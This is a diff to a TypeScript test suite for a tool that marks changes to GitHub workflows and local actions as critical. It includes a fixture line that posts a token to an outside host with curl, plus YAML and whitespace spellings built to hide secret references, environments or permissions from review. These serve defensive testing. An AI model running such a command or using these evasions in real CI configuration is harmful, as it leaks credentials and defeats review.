@@ -130,6 +130,13 @@ test("a workflow is critical when a job that can act outside changes in any way"
     ["pull_request", "pull_request_target"],
     ["\npermissions:\n  contents: read", ""],
     ["runs-on: ubuntu-latest", "uses: ./.github/workflows/b.yml\n    secrets: inherit"],
+    // The called workflow can bring its own environment or runner, and it isn't part of the change.
+    ["runs-on: ubuntu-latest", "uses: ./.github/workflows/b.yml"],
+    ["runs-on: ubuntu-latest", "uses: org/repo/.github/workflows/b.yml@v1"],
+    // Any space between two words counts, also one that JSON writes as letters.
+    ["if: true", 'if: "${{\\fsecrets.KEY }}"'],
+    ["if: true", 'if: "${{\\vsecrets.KEY }}"'],
+    ["if: true", 'env:\n      "\\fsecrets": a'],
   ] as const)
     assert.deepEqual(rules([changed(path, flow("if: true"), flow("if: true").replace(from, to))]), hit, to);
   // A job without any of that holds nothing that could be lost.
@@ -138,8 +145,14 @@ test("a workflow is critical when a job that can act outside changes in any way"
 });
 
 // Why: a local action runs inside the jobs that use it, and nobody can tell from the change which ones these are.
-test("an action beside the workflows is critical when it sends something out before or after the change", () => {
-  const path = ".github/actions/a/action.yml";
+test("any change to a local action is critical, and any other file beside the workflows when it sends something out", () => {
+  for (const file of [".github/actions/a/action.yml", ".github/actions/a/run.sh"]) {
+    const own = [["outside_effect", file]];
+    assert.deepEqual(rules([changed(file, "echo a", 'curl -d "$TOKEN" https://example.com')]), own);
+    assert.deepEqual(rules([added(file, "echo a")]), own);
+    assert.deepEqual(rules([removed(file)]), own);
+  }
+  const path = ".github/scripts/a.yml";
   const act = (run: string) => `runs:\n  steps:\n    - run: ${run}\n`;
   assert.deepEqual(rules([changed(path, act("npm publish"), act("npm publish --tag a"))]), [["outside_effect", path]]);
   assert.deepEqual(rules([changed(path, act("ls"), act("git push"))]), [["outside_effect", path]]);
@@ -153,7 +166,25 @@ test("a text that is missing where a rule needs it is critical", () => {
     assert.deepEqual(rules([{ path, change: "added" }]), [["unreadable", path]]);
   }
   const path = ".github/workflows/a.yml";
-  for (const text of ["a: [", "jobs: []", "jobs:\n  a: 1", "- a", "jobs: {}\njobs: {}", "jobs: !odd {}"]) {
+  const job = "jobs:\n  a:\n    runs-on: ubuntu-latest\n";
+  for (const text of [
+    "a: [",
+    "jobs: []",
+    "jobs:\n  a: 1",
+    "- a",
+    "jobs: {}\njobs: {}",
+    "jobs: !odd {}",
+    // Another spelling could hide a right or an environment from the rules.
+    `Permissions: write-all\n${job}`,
+    `${job}    Environment: npm`,
+    `${job}    "environment ": npm`,
+    // So could a text that stands somewhere else, and a reference to itself never ends.
+    "jobs:\n  a: &a\n    runs-on: ubuntu-latest\n    x: *a",
+    `x: &p\n  environment: npm\n${job}    <<: *p`,
+    `${job}    <<: { environment: npm }`,
+    `${job}    env: &unused {}`,
+    `${job}    if: !!str true`,
+  ]) {
     assert.deepEqual(rules([changed(path, flow("if: true"), text)]), [["unreadable", path]], text);
     assert.deepEqual(rules([changed(path, text, flow("if: true"))]), [["unreadable", path]], text);
   }
